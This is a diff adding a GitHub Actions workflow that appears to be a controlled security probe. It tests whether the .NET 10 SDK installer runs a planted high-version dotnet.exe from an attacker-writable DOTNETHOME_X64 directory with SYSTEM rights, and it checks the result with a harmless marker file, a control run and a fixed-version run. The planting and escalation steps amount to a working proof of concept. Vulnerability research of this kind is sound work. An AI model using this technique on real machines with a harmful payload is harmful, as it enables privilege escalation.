@@ -1,0 +1,156 @@
+name: H36 R3 installer DOTNETHOME custom-path SYSTEM custom-action probe (inert)
+
+# Round 3, 2026-12-15. Public served artifacts only; inert synthetic marker.
+# Hypothesis: the 10.0.405 Windows SDK Burn bundle still honours the overridable
+# DOTNETHOME_X64 variable and passes DOTNETHOME to its MSIs; the SDK MSI's
+# deferred, Impersonate=no custom action executes [DOTNETHOME]\dotnet.exe.
+# A pre-existing high-version dotnet.exe / sdk\**\dotnet.dll in an attacker-writable
+# custom directory can therefore run in the elevated custom-action context.
+# Arms: planted10 (10.0.405 + DOTNETHOME_X64), control10 (10.0.405, no custom path),
+# fixed11 (11.0.101 + DOTNETHOME_X64; DOTNETHOME support removed in 11.0).
+
+on:
+  push:
+    branches: [ 'h36-r3-*' ]
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  probe:
+    strategy:
+      fail-fast: false
+      matrix:
+        include:
+          - arm: planted10
+            sdk: '10.0.405'
+            url: 'https://builds.dotnet.microsoft.com/dotnet/Sdk/10.0.405/dotnet-sdk-10.0.405-win-x64.exe'
+            sha512: 'ec357d38b3fdc215d7742902d40253b4927384c765abe0e3e066d42e0641b7bd7aa05f0b76bf1e8887e7fcb2d8796abea447c87d245c7b801262f4a354af8be3'
+            custom: 'true'
+          - arm: control10
+            sdk: '10.0.405'
+            url: 'https://builds.dotnet.microsoft.com/dotnet/Sdk/10.0.405/dotnet-sdk-10.0.405-win-x64.exe'
+            sha512: 'ec357d38b3fdc215d7742902d40253b4927384c765abe0e3e066d42e0641b7bd7aa05f0b76bf1e8887e7fcb2d8796abea447c87d245c7b801262f4a354af8be3'
+            custom: 'false'
+          - arm: fixed11
+            sdk: '11.0.101'
+            url: 'https://builds.dotnet.microsoft.com/dotnet/Sdk/11.0.101/dotnet-sdk-11.0.101-win-x64.exe'
+            sha512: 'dae70914bccce3340ab9673307ea2088d930df9de7f8e79a0cadd53980951b1f379ec943429c71d48e20aae897f51b2bc1a74c9324df5d5e9441111e51899c14'
+            custom: 'true'
+    runs-on: windows-2025
+    timeout-minutes: 45
+    env:
+      SDKVER: ${{ matrix.sdk }}
+      CUSTOM: ${{ matrix.custom }}
+      ARM: ${{ matrix.arm }}
+    steps:
+      - name: Context
+        shell: pwsh
+        run: |
+          "H36R3 ARM=$env:ARM SDK=$env:SDKVER CUSTOM=$env:CUSTOM"
+          "H36R3 RUNNER: $env:RUNNER_OS $env:ImageOS $env:ImageVersion"
+          "H36R3 USER: $(whoami)"
+          $id = [Security.Principal.WindowsIdentity]::GetCurrent()
+          $pr = New-Object Security.Principal.WindowsPrincipal($id)
+          "H36R3 ISADMIN: $($pr.IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator))"
+          "H36R3 ISPRIV: $([Environment]::IsPrivilegedProcess)"
+          "H36R3 SDKS:"
+          dotnet --list-sdks
+
+      - name: Build inert marker app (self-contained single-file dotnet.exe and framework-dependent dotnet.dll)
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          $env:DOTNET_CLI_TELEMETRY_OPTOUT = '1'
+          $env:DOTNET_NOLOGO = '1'
+          $src = 'C:\h36\src'
+          New-Item -ItemType Directory -Force -Path $src | Out-Null
+          Set-Location $src
+          dotnet new console -n Marker --framework net10.0 --force | Out-Host
+          $prog = @'
+          using System;
+          using System.Diagnostics;
+          using System.IO;
+
+          class Program
+          {
+              static int Main(string[] args)
+              {
+                  try
+                  {
+            Directory.CreateDirectory(@"C:\h36");
+            string who = "";
+            try
+            {
+                var psi = new ProcessStartInfo("whoami") { RedirectStandardOutput = true, UseShellExecute = false, CreateNoWindow = true };
+                var p = Process.Start(psi);
+                if (p != null) { who = p.StandardOutput.ReadToEnd().Trim(); p.WaitForExit(); }
+                else { who = "whoami-null"; }
+            }
+            catch (Exception ex) { who = "whoami-error:" + ex.Message; }
+            string msg = $"H36R3-MARKER whoami={who} user={Environment.UserName} pid={Environment.ProcessId} args={string.Join("|", args)}\n";
+            File.WriteAllText(@"C:\h36\marker.txt", msg);
+            try { File.WriteAllText(@"C:\Windows\System32\h36-marker.txt", msg); } catch (Exception ex) { File.AppendAllText(@"C:\h36\marker.txt", "system32-error=" + ex.Message + "\n"); }
+                  }
+                  catch (Exception ex) { try { File.WriteAllText(@"C:\h36\marker-error.txt", ex.ToString()); } catch {} }
+                  return 0;
+              }
+          }
+          '@
+          Set-Content -Path (Join-Path $src 'Marker\Program.cs') -Value $prog -Encoding UTF8
+          $common = @('-p:AssemblyName=dotnet','-p:Version=99.0.0.0','-p:AssemblyVersion=99.0.0.0','-p:FileVersion=99.0.0.0','-p:InformationalVersion=99.0.0.0')
+          dotnet publish (Join-Path $src 'Marker\Marker.csproj') -c Release -r win-x64 --self-contained true -p:PublishSingleFile=true @common -o 'C:\h36\out-single' | Out-Host
+          dotnet publish (Join-Path $src 'Marker\Marker.csproj') -c Release -r win-x64 --self-contained false @common -o 'C:\h36\out-fx' | Out-Host
+          "H36R3 OUT-SINGLE:"; Get-ChildItem 'C:\h36\out-single' | Select-Object Name,Length | Format-Table | Out-String | Write-Output
+          "H36R3 OUT-FX:"; Get-ChildItem 'C:\h36\out-fx' | Select-Object Name,Length | Format-Table | Out-String | Write-Output
+          $sx = Get-Item 'C:\h36\out-single\dotnet.exe'
+          $fx = Get-Item 'C:\h36\out-fx\dotnet.dll'
+          "H36R3 BUILD single-exe-fileversion=$($sx.VersionInfo.FileVersion) fx-dll-fileversion=$($fx.VersionInfo.FileVersion)"
+
+      - name: Plant marker in attacker-writable custom directory
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          $dest = 'C:\h36\dotnethome'
+          New-Item -ItemType Directory -Force -Path (Join-Path $dest "sdk\$env:SDKVER") | Out-Null
+          Copy-Item 'C:\h36\out-single\dotnet.exe' (Join-Path $dest 'dotnet.exe') -Force
+          Copy-Item 'C:\h36\out-fx\dotnet.dll' (Join-Path $dest "sdk\$env:SDKVER\dotnet.dll") -Force
+          Copy-Item 'C:\h36\out-fx\dotnet.dll' (Join-Path $dest 'dotnet.dll') -Force
+          Copy-Item 'C:\h36\out-fx\dotnet.runtimeconfig.json' (Join-Path $dest 'dotnet.runtimeconfig.json') -Force
+          Copy-Item 'C:\h36\out-fx\dotnet.deps.json' (Join-Path $dest 'dotnet.deps.json') -Force
+          "H36R3 PLANTED exe=$((Get-Item (Join-Path $dest 'dotnet.exe')).VersionInfo.FileVersion) sdk-dll=$((Get-Item (Join-Path $dest "sdk\$env:SDKVER\dotnet.dll")).VersionInfo.FileVersion)"
+          "H36R3 PLANTED sha256-exe=$((Get-FileHash -Algorithm SHA256 (Join-Path $dest 'dotnet.exe')).Hash) sha256-dll=$((Get-FileHash -Algorithm SHA256 (Join-Path $dest "sdk\$env:SDKVER\dotnet.dll")).Hash)"
+
+      - name: Download, verify and run the public SDK bundle
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          $exe = 'C:\h36\bundle.exe'
+          Invoke-WebRequest -Uri '${{ matrix.url }}' -OutFile $exe -UseBasicParsing
+          $h = (Get-FileHash -Algorithm SHA512 $exe).Hash
+          "H36R3 BUNDLE size=$((Get-Item $exe).Length) sha512=$h"
+          if ($h -ne '${{ matrix.sha512 }}') { throw 'bundle hash mismatch' }
+          $sig = Get-AuthenticodeSignature $exe
+          "H36R3 AUTHENTICODE status=$($sig.Status) signer=$($sig.SignerCertificate.Subject)"
+          $argList = @('/install','/quiet','/norestart')
+          if ($env:CUSTOM -eq 'true') { $argList += 'DOTNETHOME_X64=C:\h36\dotnethome' }
+          "H36R3 RUNARGS=$($argList -join ' ')"
+          $p = Start-Process -FilePath $exe -ArgumentList $argList -Wait -PassThru -NoNewWindow
+          "H36R3 BUNDLE_EXIT=$($p.ExitCode)"
+          Start-Sleep -Seconds 3
+
+      - name: Read results
+        shell: pwsh
+        if: always()
+        run: |
+          $ErrorActionPreference = 'Continue'
+          $dest = 'C:\h36\dotnethome'
+          "H36R3 RESULT ARM=$env:ARM SDK=$env:SDKVER CUSTOM=$env:CUSTOM"
+          foreach ($m in @('C:\h36\marker.txt','C:\Windows\System32\h36-marker.txt','C:\h36\marker-error.txt')) {
+            if (Test-Path $m) { "H36R3 MARKER_FILE=$m"; Get-Content $m } else { "H36R3 MARKER_FILE_ABSENT=$m" }
+          }
+          foreach ($f in @((Join-Path $dest 'dotnet.exe'), (Join-Path $dest "sdk\$env:SDKVER\dotnet.dll"), (Join-Path 'C:\Program Files\dotnet' "sdk\$env:SDKVER\dotnet.dll"))) {
+            if (Test-Path $f) { "H36R3 FILE_PRESENT=$f version=$((Get-Item $f).VersionInfo.FileVersion) sha256=$((Get-FileHash -Algorithm SHA256 $f).Hash)" } else { "H36R3 FILE_ABSENT=$f" }
+          }
+          "H36R3 SDKS_AFTER:"; dotnet --list-sdks
